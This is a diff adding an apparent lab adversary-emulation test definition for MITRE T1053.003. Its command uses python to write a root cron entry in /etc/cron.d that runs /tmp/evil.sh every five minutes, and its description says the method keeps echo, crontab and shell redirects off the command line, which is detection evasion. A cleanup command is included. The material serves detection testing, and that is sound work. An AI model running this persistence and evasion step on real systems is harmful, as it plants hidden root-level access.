@@ -1,0 +1,11 @@
+attack_technique: T1053.003
+display_name: Cron persistence (lab custom)
+atomic_tests:
+- name: write /etc/cron.d entry from python
+  description: Same result as Atomic T1053.003 test 3, but the file is written by python, so no echo/crontab/shell redirect appears on a command line.
+  supported_platforms: [linux]
+  executor:
+    name: sh
+    command: |
+      python3 -c "open('/etc/cron.d/lab-py-persist','w').write('*/5 * * * * root /tmp/evil.sh\n')"
+    cleanup_command: rm -f /etc/cron.d/lab-py-persist
